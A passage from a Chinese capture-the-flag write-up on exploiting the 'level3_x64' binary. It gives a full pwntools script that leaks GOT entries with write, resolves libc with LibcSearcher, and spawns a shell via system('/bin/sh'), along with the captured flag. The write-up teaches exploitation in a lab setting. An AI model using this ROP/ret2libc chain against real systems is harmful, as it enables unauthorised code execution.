+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line">g = <span class="keyword">lambda</span> name: u64(leak[elf.got[name] - write_got:][:<span class="number">8</span>])</span><br></pre></td></tr></table></figure>
+
+<p>这一行做了两次切片：</p>
+<table>
+<thead>
+<tr>
+<th>片段</th>
+<th>作用</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>elf.got[name] - write_got</code></td>
+<td>算出目标符号相对于 <code>write_got</code> 的起始偏移</td>
+</tr>
+<tr>
+<td><code>leak[偏移:]</code></td>
+<td>从这个偏移一直切到末尾</td>
+</tr>
+<tr>
+<td><code>[:8]</code></td>
+<td>只取前 8 字节，也就是一个 64 位地址</td>
+</tr>
+<tr>
+<td><code>u64(...)</code></td>
+<td>按小端序解释成整数</td>
+</tr>
+</tbody></table>
+<p>为什么不只泄露 8 字节？因为 <strong><code>rdx</code> 我们改不了，它固定是 <code>0x200</code></strong>。程序给多少我们收多少，多出来的字节忽略即可。</p>
+<p>用 <code>write</code> 而不是 <code>puts</code> 泄露，还有一个好处：<code>write</code> 是二进制安全的，给多少字节就写多少字节，不会在 <code>\x00</code> 处停下；<code>puts</code> 遇到 <code>\x00</code> 就结束，只能打印到第一个零字节。GOT 里全是二进制地址，用 <code>write</code> 一次 dump 最省事。</p>
+<details class="note nx-note think">
+<summary><p><strong>思考 07｜为什么不能只泄露 8 字节，非要打 <code>0x200</code>？</strong></p>
+</summary>
+<div class="nx-note__body"><p>不是不想，是做不到。<code>write</code> 的第三个参数 <code>count</code> 在 <code>rdx</code> 里，而 <code>rdx</code> 是 <code>read</code> 之前设好的 <code>0x200</code>，我们手里没有 <code>pop rdx</code>，改不了它。</p>
+<p>能选的只有两个：</p>
+<ul>
+<li>用 <code>write</code>，长度固定 <code>0x200</code>，一次 dump 一大片；</li>
+<li>换别的输出函数，比如 <code>puts</code>，长度不受 <code>rdx</code> 控制，但 <code>puts</code> 遇 <code>\x00</code> 停，只能打印到第一个零字节，适合单个地址的低 6 字节。</li>
+</ul>
+<p>这题既然 <code>rdx</code> 白给了 <code>0x200</code>，就顺着它用 <code>write</code> 多拿几个符号，反而方便后面查 libc。</p>
+</div>
+</details>
+
+<h2 id="栈对齐：链子前面为什么要加一个-ret"><a href="#栈对齐：链子前面为什么要加一个-ret" class="headerlink" title="栈对齐：链子前面为什么要加一个 ret"></a>栈对齐：链子前面为什么要加一个 ret</h2><p class="kp-index"><span class="kp-index__no">07</span><span class="kp-index__name">栈对齐</span><span class="kp-index__lv">Lv.3</span></p>
+
+<p>exp 里两段链子都以 <code>p64(ret)</code> 开头。这个 <code>ret</code> 不是装饰，是在调栈的奇偶。</p>
+<p>SysV 的规则：</p>
+<ul>
+<li><code>call</code> 之前，<code>rsp % 16 == 0</code>；</li>
+<li><code>call</code> 会把返回地址压栈，所以<strong>进入函数时 <code>rsp % 16 == 8</code></strong>；</li>
+<li>函数内部如果用 <code>movaps</code> 之类的 SSE 指令，会要求栈地址 16 字节对齐，<code>rsp</code> 不对就直接 <code>SIGSEGV</code>。</li>
+</ul>
+<p><code>system</code> 内部就可能有 <code>movaps</code>。所以进 <code>system</code> 时，<code>rsp % 16</code> 必须是 <code>8</code>。</p>
+<p>每执行一次 <code>pop</code> 或 <code>ret</code>，<code>rsp</code> 移动 8 字节，<code>rsp % 16</code> 就翻转一次。把第一段和第二段的关键节点列出来：</p>
+<table>
+<thead>
+<tr>
+<th>进入的位置</th>
+<th>第一段（有链首 <code>ret</code>）</th>
+<th>第二段（有链首 <code>ret</code>）</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>链首 <code>ret</code></td>
+<td><code>0</code></td>
+<td><code>0</code></td>
+</tr>
+<tr>
+<td><code>pop rdi; ret</code></td>
+<td><code>8</code></td>
+<td><code>8</code></td>
+</tr>
+<tr>
+<td><code>pop rsi; pop r15; ret</code></td>
+<td><code>8</code></td>
+<td>—</td>
+</tr>
+<tr>
+<td><code>write@plt</code></td>
+<td><code>0</code></td>
+<td>—</td>
+</tr>
+<tr>
+<td><code>vulnerable_function</code></td>
+<td><code>8</code></td>
+<td>—</td>
+</tr>
+<tr>
+<td><code>system</code></td>
+<td>—</td>
+<td><code>8</code> ✓</td>
+</tr>
+</tbody></table>
+<p>拆开看：</p>
+<ul>
+<li>第一段进入 <code>write@plt</code> 时 <code>rsp % 16 == 0</code>，严格说是不对齐的。但 <code>write</code> 只是一个系统调用包装，不用 <code>movaps</code>，所以能跑；</li>
+<li><code>write</code> 返回后跳回 <code>vulnerable_function</code>，这时 <code>rsp % 16 == 8</code>，正好是函数入口该有的对齐；</li>
+<li>第二次 <code>vulnerable_function</code> 返回后进入第二段，链首 <code>ret</code> 再把奇偶翻一次，最后进入 <code>system</code> 时是 <code>8</code>，正确。</li>
+</ul>
+<p>如果第一段不加那个 <code>ret</code>，<code>write</code> 倒是能以 <code>8</code> 进入（对齐正确），但它返回 <code>vulnerable_function</code> 时会变成 <code>0</code>，第二段的 <code>system</code> 就会在 <code>rsp % 16 == 0</code> 时进入——轻则崩在 <code>movaps</code>，重则控制流直接跑飞。</p>
+<p>所以这个 <code>ret</code> 的真正作用，是<strong>为第二段的 <code>system</code> 调好奇偶</strong>，而不是为了 <code>write</code>。</p>
+<details class="note nx-note think">
+<summary><p><strong>思考 08｜为什么 <code>ret</code> 要放在链子最前面，而不是放在 <code>system</code> 后面？</strong></p>
+</summary>
+<div class="nx-note__body"><p>因为栈是从低地址往高地址“取”的。链首的 <code>ret</code> 会先执行，它把 <code>rsp</code> 往下移动 8 字节，于是<strong>它后面所有槽位相对于入口的奇偶都翻了一次</strong>。</p>
+<p>如果把它放到 <code>system</code> 后面，它就不再是“调整对齐的 gadget”，而变成了 <code>system</code> 的返回地址——<code>system</code> 执行完会 <code>ret</code> 到它，然后它再 <code>ret</code> 到栈上的下一个值。那不是调对齐，那是给 <code>system</code> 安排后事。</p>
+<p>规则可以记成：<strong>要调整进入某个函数时的对齐，就把 <code>ret</code> 插在那个函数之前；而且只需要一个。</strong></p>
+</div>
+</details>
+
+<h2 id="写-exp：两次输入的时序"><a href="#写-exp：两次输入的时序" class="headerlink" title="写 exp：两次输入的时序"></a>写 exp：两次输入的时序</h2><p class="kp-index"><span class="kp-index__no">08</span><span class="kp-index__name">输入时序同步</span><span class="kp-index__lv">Lv.3</span></p>
+
+<p>万事就绪，开始写脚本：</p>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="keyword">from</span> LibcSearcher <span class="keyword">import</span> *</span><br><span class="line"><span class="keyword">from</span> pwn <span class="keyword">import</span> *</span><br><span class="line"></span><br><span class="line">elf = ELF(<span class="string">&quot;./level3_x64&quot;</span>)</span><br><span class="line"></span><br><span class="line">HOST = <span class="string">&#x27;30f55f37d038e34fcb56f1ed.tcp-ctf2.dasctf.com&#x27;</span></span><br><span class="line">PORT = <span class="number">9999</span></span><br><span class="line">context(os=<span class="string">&#x27;linux&#x27;</span>, arch=<span class="string">&#x27;amd64&#x27;</span>, log_level=<span class="string">&#x27;debug&#x27;</span>)</span><br><span class="line">context.terminal = [<span class="string">&quot;tmux&quot;</span>, <span class="string">&quot;new-window&quot;</span>]</span><br><span class="line"></span><br><span class="line">local = <span class="number">0</span></span><br><span class="line"><span class="keyword">if</span> local == <span class="number">1</span>:</span><br><span class="line">    io = gdb.debug(<span class="string">&quot;./level3_x64&quot;</span>, gdbscript=<span class="string">&#x27;&#x27;&#x27;</span></span><br><span class="line"><span class="string">        b *main</span></span><br><span class="line"><span class="string">        continue</span></span><br><span class="line"><span class="string">    &#x27;&#x27;&#x27;</span>)</span><br><span class="line"><span class="keyword">else</span>:</span><br><span class="line">    io = remote(HOST, PORT, ssl=<span class="literal">True</span>, sni=HOST)</span><br><span class="line"></span><br><span class="line">write_got = elf.got[<span class="string">&#x27;write&#x27;</span>]</span><br><span class="line">write_plt = elf.plt[<span class="string">&#x27;write&#x27;</span>]</span><br><span class="line">pop_rdi_ret       = <span class="number">0x4006b3</span></span><br><span class="line">pop_rsi_r15_ret   = <span class="number">0x4006b1</span></span><br><span class="line">ret               = <span class="number">0x400499</span></span><br><span class="line">vul_func          = <span class="number">0x4005e6</span></span><br><span class="line"></span><br><span class="line">PADDING = <span class="number">128</span> + <span class="number">8</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 第一段：write(1, write_got, 0x200)，然后回到 vulnerable_function 再来一次</span></span><br><span class="line">io.recvuntil(<span class="string">b&quot;Input:\n&quot;</span>)</span><br><span class="line">payload  = <span class="string">b&#x27;A&#x27;</span> * PADDING</span><br><span class="line">payload += p64(ret)                              <span class="comment"># 对齐</span></span><br><span class="line">payload += p64(pop_rdi_ret) + p64(<span class="number">1</span>)             <span class="comment"># rdi = 1</span></span><br><span class="line">payload += p64(pop_rsi_r15_ret) + p64(write_got) + p64(<span class="number">0</span>)  <span class="comment"># rsi = write_got, r15 = 填充</span></span><br><span class="line">payload += p64(write_plt)                        <span class="comment"># write(1, write_got, 0x200)</span></span><br><span class="line">payload += p64(vul_func)                         <span class="comment"># 回到 vulnerable_function</span></span><br><span class="line">io.sendline(payload)</span><br><span class="line"></span><br><span class="line">leak = io.recvn(<span class="number">0x200</span>)</span><br><span class="line"></span><br><span class="line">g = <span class="keyword">lambda</span> name: u64(leak[elf.got[name] - write_got:][:<span class="number">8</span>])</span><br><span class="line">write_addr = g(<span class="string">&quot;write&quot;</span>)</span><br><span class="line">read_addr = g(<span class="string">&quot;read&quot;</span>)</span><br><span class="line">main_addr = g(<span class="string">&quot;__libc_start_main&quot;</span>)</span><br><span class="line"></span><br><span class="line">libc = LibcSearcher(<span class="string">&quot;write&quot;</span>, write_addr)</span><br><span class="line">libc.add_condition(<span class="string">&quot;read&quot;</span>, read_addr)</span><br><span class="line">libc.add_condition(<span class="string">&quot;__libc_start_main&quot;</span>, main_addr)</span><br><span class="line"></span><br><span class="line">libc_base = write_addr - libc.dump(<span class="string">&#x27;write&#x27;</span>)</span><br><span class="line">system = libc_base + libc.dump(<span class="string">&#x27;system&#x27;</span>)</span><br><span class="line">bin_sh = libc_base + libc.dump(<span class="string">&#x27;str_bin_sh&#x27;</span>)</span><br><span class="line"></span><br><span class="line">success(<span class="string">&#x27;libc_base: &#x27;</span> + <span class="built_in">hex</span>(libc_base))</span><br><span class="line">success(<span class="string">&#x27;system:    &#x27;</span> + <span class="built_in">hex</span>(system))</span><br><span class="line">success(<span class="string">&#x27;bin_sh:    &#x27;</span> + <span class="built_in">hex</span>(bin_sh))</span><br><span class="line"></span><br><span class="line"><span class="comment"># 第一段打完后，vulnerable_function 会再打印一次 &quot;Input:\n&quot;，先收掉再发第二段</span></span><br><span class="line">io.recvuntil(<span class="string">b&quot;Input:\n&quot;</span>)</span><br><span class="line"></span><br><span class="line"><span class="comment"># 第二段：system(&quot;/bin/sh&quot;)</span></span><br><span class="line">payload  = <span class="string">b&#x27;A&#x27;</span> * PADDING</span><br><span class="line">payload += p64(ret)                              <span class="comment"># 对齐</span></span><br><span class="line">payload += p64(pop_rdi_ret) + p64(bin_sh)        <span class="comment"># rdi = &quot;/bin/sh&quot;</span></span><br><span class="line">payload += p64(system)                           <span class="comment"># system(&quot;/bin/sh&quot;)</span></span><br><span class="line">io.sendline(payload)</span><br><span class="line"></span><br><span class="line">io.interactive()</span><br></pre></td></tr></table></figure>
+
+<p>几个容易忽略的点：</p>
+<p><strong>第一段结尾回 <code>vulnerable_function</code>，不是回 <code>main</code>。</strong> <code>main</code> 的第一件事也是调用 <code>vulnerable_function</code>，直接回 <code>vul_func</code> 少走一步，也不用管 <code>main</code> 里那句 Hello World 的输出。</p>
+<p><strong><code>recvuntil(b&quot;Input:\n&quot;)</code> 要收两次。</strong> 第一次是程序启动时打印的；第二次是第一段 <code>write</code> 泄露完、<code>vulnerable_function</code> 重新打印的。如果第二次不收，<code>interactive()</code> 里会先看到一行残留的 <code>Input:</code>。</p>
+<p><strong>用 <code>recvn(0x200)</code>，不要用 <code>recv(0x200)</code>。</strong> TCP 是流，<code>recv</code> 只保证“返回当前能读到的数据”，不保证一次读满 <code>0x200</code>。如果只读到 200 字节，后面的切片偏移就全错了。<code>recvn(n)</code> 会一直读到 <code>n</code> 字节为止。</p>
+<p><strong><code>sendline</code> 末尾的换行不影响溢出。</strong> <code>read</code> 不看换行，读到数据就返回；换行只是多出来的一字节，落在返回地址之后，没人管它。</p>
+<details class="note nx-note think">
+<summary><p><strong>思考 09｜<code>recv(0x200)</code> 和 <code>recvn(0x200)</code> 到底差在哪？</strong></p>
+</summary>
+<div class="nx-note__body"><p><code>recv(n)</code> 是“最多读 n 字节”，它属于<strong>尽力而为</strong>：内核缓冲区里现在有多少就返回多少，可能 512 字节，也可能 200 字节，还可能只有几十字节。</p>
+<p><code>recvn(n)</code> 是“必须读满 n 字节”，它会循环调用 <code>recv</code>，直到凑够 <code>n</code> 字节或者连接断开。</p>
+<p>这里 <code>leak</code> 后面要按固定偏移切片：</p>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line">leak[<span class="number">0x00</span>:<span class="number">0x08</span>]   <span class="comment"># write</span></span><br><span class="line">leak[<span class="number">0x08</span>:<span class="number">0x10</span>]   <span class="comment"># read</span></span><br><span class="line">leak[<span class="number">0x10</span>:<span class="number">0x18</span>]   <span class="comment"># __libc_start_main</span></span><br></pre></td></tr></table></figure>
+
+<p>只要 <code>leak</code> 少一个字节，后面所有偏移都会整体错位，算出来的地址全是垃圾。所以必须用 <code>recvn</code>。</p>
+</div>
+</details>
+
+<h2 id="算-libc：为什么要多给几个函数地址"><a href="#算-libc：为什么要多给几个函数地址" class="headerlink" title="算 libc：为什么要多给几个函数地址"></a>算 libc：为什么要多给几个函数地址</h2><p class="kp-index"><span class="kp-index__no">09</span><span class="kp-index__name">LibcSearcher</span><span class="kp-index__lv">Lv.3</span></p>
+
+<p>拿到三个真实地址后，交给 <code>LibcSearcher</code> 反查版本：</p>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line">libc = LibcSearcher(<span class="string">&quot;write&quot;</span>, write_addr)</span><br><span class="line">libc.add_condition(<span class="string">&quot;read&quot;</span>, read_addr)</span><br><span class="line">libc.add_condition(<span class="string">&quot;__libc_start_main&quot;</span>, main_addr)</span><br><span class="line"></span><br><span class="line">libc_base = write_addr - libc.dump(<span class="string">&#x27;write&#x27;</span>)</span><br><span class="line">system = libc_base + libc.dump(<span class="string">&#x27;system&#x27;</span>)</span><br><span class="line">bin_sh = libc_base + libc.dump(<span class="string">&#x27;str_bin_sh&#x27;</span>)</span><br></pre></td></tr></table></figure>
+
+<p>为什么不用一个地址就够了？因为 <code>LibcSearcher</code> 匹配的是<strong>地址低位</strong>。ASLR 随机的是页的基址，页内偏移（低 12 位）在同一个 libc 版本里是固定的。只给一个地址，能对上这个低位的 libc 可能有一大堆；给三个地址，三组相对偏移同时对上，候选就少多了。</p>
+<p>这题泄露的三个符号都来自同一次运行、同一个 libc，所以它们之间的差值也是固定的：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">read_addr  - write_addr  = read_offset  - write_offset</span><br><span class="line">main_addr  - write_addr  = main_offset  - write_offset</span><br></pre></td></tr></table></figure>
+
+<p><code>add_condition</code> 干的就是把这两个差值也纳入筛选。</p>
+<p>跑起来：</p>
+<p><img src="/2026/11/29/pwn-ctf-jarvisoj-level3-x64/14-flag.png" alt="LibcSearcher 的结果"></p>
+<p><em>图 14：LibcSearcher 列出两个 2.23 的候选，选 <code>0</code>；随后算出 <code>libc_base</code>、<code>system</code>、<code>bin_sh</code>，第二段 payload 发出去后拿到 shell</em></p>
+<p>截图里剩下两个候选：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">0 - libc6_2.23-0ubuntu11_amd64</span><br><span class="line">1 - libc6_2.23-0ubuntu10_amd64</span><br></pre></td></tr></table></figure>
+
+<p>两个都是 64 位的 2.23，偏移非常接近，选哪个一般都能打通；这里选 <code>0</code>。</p>
+<p><code>libc.dump(&#39;write&#39;)</code> 返回的是 <strong><code>write</code> 在 libc 里的偏移</strong>，不是地址。所以：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">libc_base = write 的真实地址 - write 的偏移</span><br><span class="line">system    = libc_base + system 的偏移</span><br><span class="line">/bin/sh   = libc_base + &quot;/bin/sh&quot; 字符串的偏移</span><br></pre></td></tr></table></figure>
+
+<p><code>/bin/sh</code> 在 <code>LibcSearcher</code> 里的符号名是 <code>str_bin_sh</code>，别写成 <code>bin_sh</code> 或者 <code>binsh</code>。</p>
+<p>如果候选为空，按顺序检查：</p>
+<ol>
+<li>泄露出来的是不是 <code>0x7f...</code>？如果是 <code>0x400...</code>，说明 GOT 还没解析；</li>
+<li>用的是不是 32 位 libc？程序是 <code>amd64</code>，必须选 64 位库；</li>
+<li>三个地址是不是来自同一次运行？跨进程混用地址会破坏相对偏移；</li>
+<li><code>LibcSearcher</code> 数据库是不是太旧？可以换 libc.rip &#x2F; libc-database 在线查。</li>
+</ol>
+<details class="note nx-note think">
+<summary><p><strong>思考 10｜如果泄露的是 <code>read</code> 而不是 <code>write</code>，基址公式要怎么改？</strong></p>
+</summary>
+<div class="nx-note__body"><p>把减数换成 <code>read</code> 的偏移就行：</p>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line">libc_base = read_addr - libc.dump(<span class="string">&#x27;read&#x27;</span>)</span><br></pre></td></tr></table></figure>
+
+<p>原理不变：<strong>任何一个已知符号的真实地址，减去它在 libc 里的偏移，都是同一个基址。</strong> <code>write</code>、<code>read</code>、<code>__libc_start_main</code> 算出来的 <code>libc_base</code> 应该完全一样，可以拿这一点互相验证。</p>
+<p>这题选 <code>write</code> 只是因为它在 GOT 里排第一，方便一次 dump 三个符号；换成 <code>read</code> 也完全能打。</p>
+</div>
+</details>
+
+<h2 id="第二段：拿到-system-和-bin-sh"><a href="#第二段：拿到-system-和-bin-sh" class="headerlink" title="第二段：拿到 system 和 &#x2F;bin&#x2F;sh"></a>第二段：拿到 system 和 &#x2F;bin&#x2F;sh</h2><p class="kp-index"><span class="kp-index__no">10</span><span class="kp-index__name">ret2libc</span><span class="kp-index__lv">Lv.4</span></p>
+
+<p><code>system</code> 和 <code>/bin/sh</code> 的地址算出来之后，第二段就很简单了：</p>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line">payload  = <span class="string">b&#x27;A&#x27;</span> * PADDING</span><br><span class="line">payload += p64(ret)                        <span class="comment"># 栈对齐</span></span><br><span class="line">payload += p64(pop_rdi_ret) + p64(bin_sh)  <span class="comment"># rdi = &quot;/bin/sh&quot;</span></span><br><span class="line">payload += p64(system)                     <span class="comment"># system(&quot;/bin/sh&quot;)</span></span><br><span class="line">io.sendline(payload)</span><br><span class="line">io.interactive()</span><br></pre></td></tr></table></figure>
+
+<p><code>system</code> 只需要一个参数，所以不需要 <code>pop rsi</code>，更不需要 <code>rdx</code>。链子执行顺序：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">vulnerable_function 的 ret</span><br><span class="line">  → ret                  （调整 rsp % 16）</span><br><span class="line">  → pop rdi; ret         （rdi = &quot;/bin/sh&quot;）</span><br><span class="line">  → system               （system(&quot;/bin/sh&quot;)）</span><br></pre></td></tr></table></figure>
+
+<p>图 14 的 debug 输出里，<code>Sent 0xa9 bytes</code> 对应第二段 payload 的长度：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">136（填充）+ 8（ret）+ 8（pop rdi）+ 8（/bin/sh）+ 8（system）= 168</span><br><span class="line">168 + 1（sendline 的换行）= 169 = 0xa9</span><br></pre></td></tr></table></figure>
+
+<p>拿到 shell 之后：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">$ cat /flag</span><br><span class="line">CTF2&#123;7d94ad7a-fece-43d1-8c21-15cecd0a2e8f&#125;</span><br></pre></td></tr></table></figure>
+
+<p>这道题的完整链路到这里就闭环了：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">溢出覆盖返回地址</span><br><span class="line">  → 第一段 write(1, write_got, 0x200) 泄露三个 libc 地址</span><br><span class="line">  → 回到 vulnerable_function，拿到第二次输入机会</span><br><span class="line">  → LibcSearcher 反查版本，算 libc_base</span><br><span class="line">  → 第二段 ret; pop rdi; /bin/sh; system</span><br><span class="line">  → shell</span><br></pre></td></tr></table></figure>
+
+<h2 id="知识点补充"><a href="#知识点补充" class="headerlink" title="知识点补充"></a>知识点补充</h2><h3 id="1-SysV-传参规则与-caller-saved"><a href="#1-SysV-传参规则与-caller-saved" class="headerlink" title="1. SysV 传参规则与 caller-saved"></a>1. SysV 传参规则与 caller-saved</h3><p>64 位 Linux 下，整数&#x2F;指针参数按顺序走寄存器：</p>
+<table>
+<thead>
+<tr>
+<th>参数</th>
+<th>寄存器</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>第 1 个</td>
+<td><code>rdi</code></td>
+</tr>
+<tr>
+<td>第 2 个</td>
+<td><code>rsi</code></td>
+</tr>
+<tr>
+<td>第 3 个</td>
+<td><code>rdx</code></td>
+</tr>
+<tr>
+<td>第 4 个</td>
+<td><code>rcx</code></td>
+</tr>
+<tr>
+<td>第 5 个</td>
+<td><code>r8</code></td>
+</tr>
+<tr>
+<td>第 6 个</td>
+<td><code>r9</code></td>
+</tr>
+<tr>
+<td>返回值</td>
+<td><code>rax</code></td>
+</tr>
+</tbody></table>
+<p>其中 <code>rax</code>、<code>rcx</code>、<code>rdx</code>、<code>rsi</code>、<code>rdi</code>、<code>r8</code>~&#96;r11&#96; 是 <strong>caller-saved</strong>：函数可以随便改，调用者不能假设调用后还保留原值。</p>
+<p>这题能“借” <code>rdx</code>，靠的是 <code>read</code> 的实现恰好没改它，不是 ABI 保证。这是逆向题里常见的“利用实现细节”，换环境要重新验证。</p>
+<h3 id="2-read-之后-rdx-为什么还在"><a href="#2-read-之后-rdx-为什么还在" class="headerlink" title="2. read 之后 rdx 为什么还在"></a>2. <code>read</code> 之后 <code>rdx</code> 为什么还在</h3><figure class="highlight text"><table><tr><td class="code"><pre><span class="line">用户态：rdi=0, rsi=buf, rdx=0x200</span><br><span class="line">  → glibc read wrapper</span><br><span class="line">    → mov eax, 0      （SYS_read）</span><br><span class="line">    → syscall</span><br><span class="line">      内核读数据，返回字节数到 rax</span><br><span class="line">      只破坏 rcx、r11；rdx 原样保留</span><br><span class="line">    → 检查返回值，ret</span><br></pre></td></tr></table></figure>
+
+<p>第一次调用还要经过 PLT 解析器。x86-64 的 <code>_dl_runtime_resolve</code> 会保存并恢复参数寄存器（包括 <code>rdi</code>、<code>rsi</code>、<code>rdx</code>），所以即使是第一次调用，<code>rdx</code> 也不会丢。</p>
+<p>验证方法：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">b *0x400619</span><br><span class="line">c</span><br><span class="line">p/x $rdx</span><br></pre></td></tr></table></figure>
+
+<p>如果显示 <code>0x200</code>，说明可以借；如果被改成了别的值，就得另想办法。</p>
+<h3 id="3-GOT-PLT-与-lazy-binding"><a href="#3-GOT-PLT-与-lazy-binding" class="headerlink" title="3. GOT &#x2F; PLT 与 lazy binding"></a>3. GOT &#x2F; PLT 与 lazy binding</h3><table>
+<thead>
+<tr>
+<th>名称</th>
+<th>是什么</th>
+<th>地址固定吗</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>write@plt</code></td>
+<td>跳板代码，<code>jmp [write@got]</code></td>
+<td>固定（No PIE）</td>
+</tr>
+<tr>
+<td><code>write@got</code></td>
+<td>存真实地址的槽，<strong>槽的地址</strong></td>
+<td>固定（No PIE）</td>
+</tr>
+<tr>
+<td><code>[write@got]</code></td>
+<td>槽里的<strong>值</strong>，第一次调用前是 PLT 桩，之后是 libc 地址</td>
+<td>每次运行可能变</td>
+</tr>
+</tbody></table>
+<p><code>.got.plt</code> 的布局：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">0x600a40  GOT[0]  .dynamic</span><br><span class="line">0x600a48  GOT[1]  link_map</span><br><span class="line">0x600a50  GOT[2]  解析器入口</span><br><span class="line">0x600a58  write</span><br><span class="line">0x600a60  read</span><br><span class="line">0x600a68  __libc_start_main</span><br><span class="line">0x600a70  __gmon_start__</span><br></pre></td></tr></table></figure>
+
+<p>槽位顺序 &#x3D; <code>.rela.plt</code> 里的条目顺序。所以“<code>write</code> 排第一”不是巧合，是链接器按重定位表分配的结果。</p>
+<h3 id="4-泄露一个符号-vs-泄露多个符号"><a href="#4-泄露一个符号-vs-泄露多个符号" class="headerlink" title="4. 泄露一个符号 vs 泄露多个符号"></a>4. 泄露一个符号 vs 泄露多个符号</h3><table>
+<thead>
+<tr>
+<th>方式</th>
+<th>优点</th>
+<th>缺点</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>只泄露一个</td>
+<td>payload 短，接收简单</td>
+<td>候选多，可能选错版本</td>
+</tr>
+<tr>
+<td>一次 dump 多个</td>
+<td>多组相对偏移约束，候选少；还能互相验证</td>
+<td>需要一次输出足够长，接收要精确</td>
+</tr>
+</tbody></table>
+<p>这题 <code>rdx = 0x200</code> 白给，正好适合一次 dump 三个。三个地址算出来的 <code>libc_base</code> 应该完全一致，可以拿来交叉验证。</p>
+<h3 id="5-write-和-puts-泄露的区别"><a href="#5-write-和-puts-泄露的区别" class="headerlink" title="5. write 和 puts 泄露的区别"></a>5. <code>write</code> 和 <code>puts</code> 泄露的区别</h3><table>
+<thead>
+<tr>
+<th>函数</th>
+<th>参数</th>
+<th>遇到 <code>\x00</code></th>
+<th>适合</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>write</code></td>
+<td><code>fd</code>、<code>buf</code>、<code>count</code></td>
+<td>照写不误</td>
+<td>dump 一整片二进制</td>
+</tr>
+<tr>
+<td><code>puts</code></td>
+<td><code>s</code></td>
+<td>停止</td>
+<td>打印单个地址的低 6 字节</td>
+</tr>
+</tbody></table>
+<p><code>puts</code> 只需要一个 <code>pop rdi</code>，但会在第一个 <code>\x00</code> 处停下；<code>write</code> 需要三个参数，但二进制安全、长度可控。这题 <code>rdx</code> 已经白给，用 <code>write</code> 更划算。</p>
+<h3 id="6-栈对齐速查"><a href="#6-栈对齐速查" class="headerlink" title="6. 栈对齐速查"></a>6. 栈对齐速查</h3><blockquote>
+<p>通过 ROP 进入 libc 函数时，如果进入那一刻 <code>rsp % 16 == 0</code>，就在链子最前面加一个 <code>ret</code>。</p>
+</blockquote>
+<p>因为每个 <code>ret</code> &#x2F; <code>pop</code> 都让 <code>rsp</code> 移动 8，加一个 <code>ret</code> 会把后面所有槽位的奇偶整体翻转。</p>
+<p>验证方法：</p>
+<ul>
+<li>gdb 在目标函数入口下断点，<code>p $rsp &amp; 0xf</code>；</li>
+<li>跑起来看是不是崩在 <code>movaps</code> 附近；</li>
+<li>加一个 <code>ret</code> 再试。</li>
+</ul>
+<p>注意：第一段的 <code>ret</code> 可能让 <code>write</code> 本身处于“不对齐”的入口，但只要 <code>write</code> 不用 SSE 对齐栈就能跑；真正必须对齐的是第二段的 <code>system</code>。</p>
+<h3 id="7-LibcSearcher-的局限"><a href="#7-LibcSearcher-的局限" class="headerlink" title="7. LibcSearcher 的局限"></a>7. LibcSearcher 的局限</h3><ul>
+<li>只凭低位匹配，一个地址的候选可能很多；</li>
+<li>数据库不一定覆盖最新或冷门的 libc；</li>
+<li>选错版本 → 偏移错 → 第二段崩。</li>
+</ul>
+<p>更现代的替代方案：</p>
+<table>
+<thead>
+<tr>
+<th>方式</th>
+<th>特点</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>题目给 libc</td>
+<td>最准，直接 <code>ELF()</code> 读符号</td>
+</tr>
+<tr>
+<td><code>LibcSearcher</code></td>
+<td>离线、脚本化，候选要手动选</td>
+</tr>
+<tr>
+<td>libc.rip &#x2F; libc-database</td>
+<td>在线按符号 + 地址查，数据更新</td>
+</tr>
+<tr>
+<td><code>pwninit</code> &#x2F; <code>patchelf</code></td>
+<td>本地把二进制和 libc、ld 配好，方便调试</td>
+</tr>
+</tbody></table>
+<h2 id="几个容易踩的坑"><a href="#几个容易踩的坑" class="headerlink" title="几个容易踩的坑"></a>几个容易踩的坑</h2><table>
+<thead>
+<tr>
+<th>#</th>
+<th>坑</th>
+<th>现象</th>
+<th>正确做法</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>1</td>
+<td>偏移只写 128</td>
+<td>返回地址没覆盖到</td>
+<td><code>128 + 8 = 136</code></td>
+</tr>
+<tr>
+<td>2</td>
+<td>找不到 <code>pop rdx</code> 就卡住</td>
+<td>以为题做不了</td>
+<td>回头看 <code>read</code> 之前的 <code>mov edx, 0x200</code></td>
+</tr>
+<tr>
+<td>3</td>
+<td><code>pop rsi; pop r15; ret</code> 少填一个值</td>
+<td>链子整体错位，跳到参数上</td>
+<td><code>rsi</code> 和 <code>r15</code> 各给 8 字节</td>
+</tr>
+<tr>
+<td>4</td>
+<td>参数传 <code>write_plt</code></td>
+<td>打印出 PLT 机器码</td>
+<td>传 <code>elf.got[&#39;write&#39;]</code></td>
+</tr>
+<tr>
+<td>5</td>
+<td>泄露没调用过的 GOT 槽</td>
+<td>泄露值是 <code>0x400...</code>，第二段崩</td>
+<td>选已经调用过的函数</td>
+</tr>
+<tr>
+<td>6</td>
+<td>用 <code>recv(0x200)</code> 收泄露</td>
+<td>短读导致切片偏移全错</td>
+<td>用 <code>recvn(0x200)</code></td>
+</tr>
+<tr>
+<td>7</td>
+<td>第二段忘记链首 <code>ret</code></td>
+<td>崩在 <code>system</code> 的 <code>movaps</code></td>
+<td>链首加一个普通 <code>ret</code></td>
+</tr>
+<tr>
+<td>8</td>
+<td>第一段不回 <code>vul_func</code></td>
+<td>进程结束，没有第二次输入</td>
